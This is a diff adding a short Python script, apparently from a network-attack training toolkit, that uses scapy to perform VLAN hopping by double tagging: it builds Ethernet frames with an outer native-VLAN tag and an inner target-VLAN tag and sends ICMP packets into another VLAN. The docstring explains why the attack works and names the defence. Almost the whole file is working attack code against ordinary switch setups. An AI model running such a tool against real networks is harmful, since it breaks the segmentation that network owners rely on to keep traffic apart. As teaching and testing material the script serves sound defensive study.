@@ -1,0 +1,20 @@
+#!/usr/bin/env python3
+"""VLAN hopping by double tagging: send a frame with two VLAN tags from an access port in the native
+VLAN. The first switch strips the outer tag (it's the native VLAN) and forwards the frame on the trunk,
+where the next switch reads the inner tag and delivers it into another VLAN. One-way only: replies
+can't come back. The defence: a native VLAN that no access port uses, or tagging the native VLAN."""
+from pyite_attack import my_mac, parser, send
+
+p = parser(__doc__.splitlines()[0])
+p.add_argument("--outer", type=int, required=True, help="outer tag: the trunk's native VLAN")
+p.add_argument("--inner", type=int, required=True, help="inner tag: the VLAN to reach")
+p.add_argument("--dst", required=True, help="IP address of the target in the inner VLAN")
+p.add_argument("--dst-mac", default="ff:ff:ff:ff:ff:ff", help="target's MAC (default broadcast)")
+p.add_argument("-c", "--count", type=int, default=5, help="frames to send (default 5)")
+a = p.parse_args()
+
+from scapy.all import ICMP, IP, Dot1Q, Ether, Raw  # noqa: E402
+
+frame = (Ether(src=my_mac(a.iface), dst=a.dst_mac) / Dot1Q(vlan=a.outer) / Dot1Q(vlan=a.inner)
+         / IP(src="198.51.100.66", dst=a.dst) / ICMP() / Raw(b"PYITE-double-tag"))
+send((frame for _ in range(a.count)), a.iface, 2, f"double-tag {a.outer}/{a.inner} -> {a.dst}")
